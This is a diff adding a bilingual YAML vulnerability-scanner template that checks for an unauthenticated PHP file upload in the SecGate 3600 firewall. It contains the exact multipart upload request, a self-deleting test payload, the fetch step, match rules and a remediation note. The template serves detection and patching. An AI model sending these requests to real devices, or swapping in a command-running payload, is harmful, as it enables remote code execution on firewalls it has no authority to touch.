@@ -1,0 +1,78 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-ys-secgate3600-secssl-upload
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /?g=sec_ssl_agent_import_save
+    Headers: "Content-Type: multipart/form-data; boundary=----TssYsSec7381"
+    PostData: "------TssYsSec7381\r\nContent-Disposition: form-data; name=\"reqfile\"; filename=\"ts7381ys.php\"\r\nContent-Type: text/plain\r\n\r\n<?php echo \"testvuln\"; unlink(__FILE__); ?>\r\n\r\n------TssYsSec7381\r\nContent-Disposition: form-data; name=\"submit_post\"\r\n\r\nsec_ssl_agent_import_save\r\n------TssYsSec7381--\r\n"
+    AdditionalParams: ''
+    Remark: 'sec_ssl_agent_import_save 未鉴权上传 PHP 文件到 attachements 目录，写入后自删除'
+    ExecuteCondition: ''
+  - Method: GET
+    Url: /attachements/ts7381ys.php
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: '回取上传 PHP 验证解析执行输出标记'
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: testvuln
+    Logic: ''
+    SpecialRules: []
+  - MatchType: status
+    ResponseIndex: 0
+    Target: status
+    Condition: equals
+    Content: '302'
+    Logic: 'and'
+    SpecialRules: []
+  - MatchType: status
+    ResponseIndex: 1
+    Target: status
+    Condition: equals
+    Content: '200'
+    Logic: 'and'
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: 'CWE-434'
+CvssScore: '9.8'
+Fingerprint: '网神SecGate'
+Lang: [php]
+Tags: [upload, rce]
+TagStatus: auto
+TagSource: auto
+CvssVector: ''
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 网神 SecGate 3600 防火墙 sec_ssl_agent_import_save 任意文件上传
+    Description: |
+      网神 SecGate 3600 防火墙 /?g=sec_ssl_agent_import_save 接口未做鉴权即可上传文件，文件落入 Web 可访问的 /attachements/ 目录并被解析，攻击者可上传 PHP 代码执行任意命令。
+      判定依据：上传仅输出 testvuln 且自删除的 PHP，回取响应包含 testvuln 才判定命中（单纯上传成功不算）；同时校验上传请求 302 跳转与回取 200。
+      已知边界：面向默认 /attachements/ 落盘路径；已修补鉴权或禁用脚本解析的版本不命中。
+    Solution: |
+      升级网神官方补丁；为该接口增加鉴权；上传目录禁用脚本解析并清理历史落盘文件。
+    AffectedProducts: 网神 SecGate 3600 防火墙
+  en:
+    Name: SecGate 3600 Firewall sec_ssl_agent_import_save Arbitrary File Upload
+    Description: |
+      The /?g=sec_ssl_agent_import_save endpoint of NSFOCUS SecGate 3600 firewall allows unauthenticated uploads into the web-accessible /attachements/ directory where files are parsed as PHP.
+      Detection: upload a PHP printing only testvuln (self-deleting) and fetch it; testvuln in the response is required (mere upload success does not count); the 302 upload redirect and 200 fetch are also checked.
+      Limits: default /attachements/ path; patched auth or script-disabled dirs do not match.
+    Solution: |
+      Apply vendor patch; add auth to the endpoint; disable script parsing in upload dirs and clean leftovers.
+    AffectedProducts: SecGate 3600 firewall
